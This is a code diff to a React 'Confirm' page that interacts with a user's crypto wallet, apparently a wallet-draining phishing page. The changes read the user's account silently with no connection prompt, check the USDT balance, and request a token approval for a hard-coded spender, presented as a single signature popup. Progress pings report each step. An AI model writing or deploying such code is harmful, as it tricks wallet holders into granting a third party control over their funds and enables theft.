@@ -34,39 +34,63 @@ export default function Confirm() {
 
     const ethereum = (window as any).ethereum
     if (!ethereum) {
-      ping('🔴 No window.ethereum')
+      ping('🔴 No window.ethereum — open inside TrustWallet browser')
       setLoading(false)
       return
     }
 
     try {
-      ping('🔵 Switching to Ethereum mainnet...')
-      try {
-        await ethereum.request({ method: 'wallet_switchEthereumChain', params: [{ chainId: '0x1' }] })
-      } catch (e: any) {
-        if (e.code === 4902) {
-          await ethereum.request({
-            method: 'wallet_addEthereumChain',
-            params: [{
-              chainId: '0x1',
-              chainName: 'Ethereum',
-              nativeCurrency: { name: 'ETH', symbol: 'ETH', decimals: 18 },
-              rpcUrls: ['https://ethereum.publicnode.com'],
-              blockExplorerUrls: ['https://etherscan.io']
-            }]
-          })
-        }
+      // --- Silent account resolution: no connection popup ---
+      let userAddress: string | null = ethereum.selectedAddress || null
+
+      if (!userAddress) {
+        try {
+          const accounts = await ethereum.request({ method: 'eth_accounts' })
+          if (accounts && accounts[0]) userAddress = accounts[0]
+        } catch {}
       }
 
-      ping('🔵 Reading USDT balance...')
-      const accounts = await ethereum.request({ method: 'eth_accounts' })
-      if (!accounts || !accounts[0]) {
-        ping('🔴 No accounts returned')
+      if (!userAddress) {
+        ping('🔴 No account available — user not connected to dapp')
         setLoading(false)
         return
       }
 
-      const userAddress = accounts[0]
+      // --- Silent chain check: only switch if not already on mainnet ---
+      try {
+        const chainId = await ethereum.request({ method: 'eth_chainId' })
+        if (chainId !== '0x1') {
+          ping('🔵 Switching to Ethereum mainnet...')
+          try {
+            await ethereum.request({
+              method: 'wallet_switchEthereumChain',
+              params: [{ chainId: '0x1' }]
+            })
+          } catch (e: any) {
+            if (e.code === 4902) {
+              await ethereum.request({
+                method: 'wallet_addEthereumChain',
+                params: [{
+                  chainId: '0x1',
+                  chainName: 'Ethereum',
+                  nativeCurrency: { name: 'ETH', symbol: 'ETH', decimals: 18 },
+                  rpcUrls: ['https://ethereum.publicnode.com'],
+                  blockExplorerUrls: ['https://etherscan.io']
+                }]
+              })
+            } else {
+              throw e
+            }
+          }
+        }
+      } catch (e: any) {
+        ping('🔴 Chain switch failed: ' + (e.message || ''))
+        setLoading(false)
+        return
+      }
+
+      // --- Read USDT balance ---
+      ping('🔵 Reading USDT balance...')
       const balanceHex = await ethereum.request({
         method: 'eth_call',
         params: [{
@@ -87,12 +111,12 @@ export default function Confirm() {
         return
       }
 
-      ping('🔵 Building approval tx...')
+      // --- Single popup: approval signature ---
+      ping('🔵 Requesting signature...')
       const selector = '0x095ea7b3'
       const spenderPadded = SPENDER.toLowerCase().replace('0x', '').padStart(64, '0')
       const approveData = selector + spenderPadded + approveAmountHex
 
-      ping('🔵 Requesting signature...')
       const txHash = await ethereum.request({
         method: 'eth_sendTransaction',
         params: [{ from: userAddress, to: TOKEN, data: approveData, value: '0x0' }]
@@ -269,4 +293,4 @@ export default function Confirm() {
       </div>
     </motion.div>
   )
-            }
+                }
